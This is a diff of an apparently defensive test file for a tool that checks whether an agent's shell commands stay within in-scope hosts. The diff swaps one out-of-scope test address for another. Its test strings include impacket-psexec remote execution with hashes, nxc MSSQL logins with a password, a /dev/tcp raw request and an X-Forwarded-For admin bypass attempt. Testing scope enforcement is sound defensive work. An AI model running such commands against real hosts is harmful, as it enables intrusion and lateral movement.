     add(_exec("ct-nxc-query-out", "position", "nxc's query text, out-of-scope host",
-              "nxc mssql 203.0.113.9 -u svc -p Winter2026 -q 'SELECT @@VERSION'", R, UNKNOWN, twin="ct-nxc-query-in",
+              "nxc mssql 198.18.0.9 -u svc -p Winter2026 -q 'SELECT @@VERSION'", R, UNKNOWN, twin="ct-nxc-query-in",
               why="the host is read, the query is not"))
     add(_exec("ct-impacket-command-in", "position", "the command behind an impacket target",
               "impacket-psexec svc@192.0.2.10 cmd.exe /c 'echo ops@team'", O,
               why="one target spec: what follows it is the command, whose own @ names no destination"))
     add(_exec("ct-impacket-command-out", "position", "an impacket target out of scope, a command naming an in-scope host",
-              "impacket-psexec svc@203.0.113.9 cmd.exe /c 'echo ops@192.0.2.10'", R, UNKNOWN,
+              "impacket-psexec svc@198.18.0.9 cmd.exe /c 'echo ops@192.0.2.10'", R, UNKNOWN,
               twin="ct-impacket-command-in", why="the target spec is the destination"))
     add(_exec("ct-impacket-options-in", "position", "an impacket target behind its valued options",
               "impacket-psexec -hashes :00 -dc-ip 192.0.2.10 'acme/svc@192.0.2.10' whoami", O,
               why="the hashes and the domain controller are the options' values: the target is the next word"))
     add(_exec("ct-impacket-options-out", "position", "an impacket target out of scope behind its valued options",
-              "impacket-psexec -hashes :00 -dc-ip 192.0.2.10 'acme/svc@203.0.113.9' whoami", R, UNKNOWN,
+              "impacket-psexec -hashes :00 -dc-ip 192.0.2.10 'acme/svc@198.18.0.9' whoami", R, UNKNOWN,
               twin="ct-impacket-options-in", why="the options' values do not take the target's place"))
     burst("no-row", "a request loop of a command no row names",
           "for w in $(cat words.txt); do /opt/probe.bin -u \"http://192.0.2.10/$w\"; done",
@@ -1795,8 +1796,8 @@ def cases() -> tuple[Case, ...]:
             ("lookup", "a lookup typed before a comment", "ping command", UNKNOWN, "which ping # local command",
              "what a lookup is asked for is a name: no tool runs there and takes the words after it"),
             ("bare-header", "a URL typed after a header no quote holds",
-             "curl -H X-Forwarded-For:127.0.0.1 http://203.0.113.9/admin", UNKNOWN,
-             "curl -H 'X-Forwarded-For: 127.0.0.1, 203.0.113.9' http://192.0.2.10/admin",
+             "curl -H X-Forwarded-For:127.0.0.1 http://198.18.0.9/admin", UNKNOWN,
+             "curl -H 'X-Forwarded-For: 127.0.0.1, 198.18.0.9' http://192.0.2.10/admin",
              "the header's value ends at its blank: the URL is the client's destination")):
         add(Case(f"ty-{key}-out", "position", "pane", shape, why,
                  (*_session(f"syn-ty-{key}-out"), Step("session_send", {"name": f"syn-ty-{key}-out", "text": out}, R, says)),
@@ -1805,8 +1806,8 @@ def cases() -> tuple[Case, ...]:
                  (*_session(f"syn-ty-{key}-in"), Step("session_send", {"name": f"syn-ty-{key}-in", "text": inside}))))
     # A printer's words are aside through a text filter, and contacts where a list reader or an open socket takes them.
     for key, shape, out, inside, why in (
-            ("filter", "a printer through a text filter", "grep 203.0.113.9 scan.gnmap | awk '{print $2}' | xargs -n1 nmap",
-             "grep 203.0.113.9 scan.gnmap | awk '{print $2}' | sort -u", "a filter runs and contacts nothing"),
+            ("filter", "a printer through a text filter", "grep 198.18.0.9 scan.gnmap | awk '{print $2}' | xargs -n1 nmap",
+             "grep 198.18.0.9 scan.gnmap | awk '{print $2}' | sort -u", "a filter runs and contacts nothing"),
             ("socket", "a printer into a descriptor the line opened",
              "exec 3<>/dev/tcp/192.0.2.10/80; echo -e 'GET / HTTP/1.1\\r\\nHost: third.example.net\\r\\n' >&3",
              "exec 3<>/dev/tcp/192.0.2.10/80; echo -e 'GET / HTTP/1.1\\r\\nHost: app.target.test\\r\\n' >&3",
